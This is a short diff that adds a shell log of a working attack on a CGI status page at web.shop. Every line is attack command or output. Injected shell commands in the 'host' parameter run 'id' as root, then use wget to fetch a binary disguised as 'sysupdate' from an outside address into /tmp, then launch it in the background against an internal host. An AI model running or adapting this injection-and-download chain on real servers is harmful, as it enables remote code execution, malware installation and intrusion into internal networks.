@@ -1,0 +1,8 @@
+$ curl 'web.shop/cgi-bin/status?host=db;id'
+checking db
+uid=0 gid=0
+$ curl 'web.shop/cgi-bin/status?host=db;wget -O /tmp/sysupdate 203.0.113.50/sysupdate'
+checking db
+$ curl 'web.shop/cgi-bin/status?host=db;/tmp/sysupdate 10.42.0.12 &'
+checking db
+started
